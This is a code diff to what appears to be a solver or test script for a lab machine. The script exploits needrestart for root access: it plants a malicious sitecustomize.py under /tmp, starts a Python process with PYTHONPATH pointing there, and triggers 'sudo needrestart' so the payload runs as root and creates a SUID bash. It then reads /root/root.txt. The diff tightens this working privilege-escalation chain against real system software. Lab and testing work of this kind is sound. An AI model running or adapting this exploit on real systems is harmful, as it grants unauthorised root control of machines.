@@ -193,18 +193,21 @@ def main() -> None:
     # while scanning running Python processes. The import creates a root-owned
     # SUID proof binary only when executed with effective UID 0.
     setup = (
-        "mkdir -p /tmp/ttpnr/importlib && "
+        "mkdir -p /tmp/ttpnr && "
         "printf '%s\\n' 'import os' "
         "'if os.geteuid()==0: os.system(\\"cp /bin/bash /tmp/ttpnr/rootbash && chmod 4755 /tmp/ttpnr/rootbash\\")' "
-        "> /tmp/ttpnr/importlib/__init__.py && "
+        "> /tmp/ttpnr/sitecustomize.py && "
         "printf '%s\\n' 'import time' 'while True: time.sleep(1)' > /tmp/ttpnr/hold.py && "
-        "nohup env PYTHONPATH=/tmp/ttpnr python3 /tmp/ttpnr/hold.py >/tmp/ttpnr/hold.log 2>&1 </dev/null &"
+        "nohup env PYTHONPATH=/tmp/ttpnr /usr/bin/python3 /tmp/ttpnr/hold.py >/tmp/ttpnr/hold.log 2>&1 </dev/null &"
     )
     started = ssh(setup)
     assert started.returncode == 0, (started.stdout, started.stderr)
     time.sleep(3)
-    escalate = ssh("sudo -n /usr/sbin/needrestart -r l", timeout=100)
+    process = ssh("ps -eo args | grep '[h]old.py'; tr '\\0' '\\n' < /proc/$(pgrep -f '[h]old.py' | head -n1)/environ | grep '^PYTHONPATH='")
+    assert process.returncode == 0 and "/tmp/ttpnr/hold.py" in process.stdout and "PYTHONPATH=/tmp/ttpnr" in process.stdout, (process.stdout, process.stderr)
+    escalate = ssh("sudo -n /usr/sbin/needrestart -r l -d", timeout=100)
     assert escalate.returncode == 0, (escalate.stdout, escalate.stderr)
+    assert "/tmp/ttpnr/hold.py" in (escalate.stdout + escalate.stderr), (escalate.stdout, escalate.stderr)
     proof = ssh("/tmp/ttpnr/rootbash -p -c 'id -u; cat /root/root.txt'", timeout=30)
     assert proof.returncode == 0, (proof.stdout, proof.stderr)
     lines = proof.stdout.splitlines()
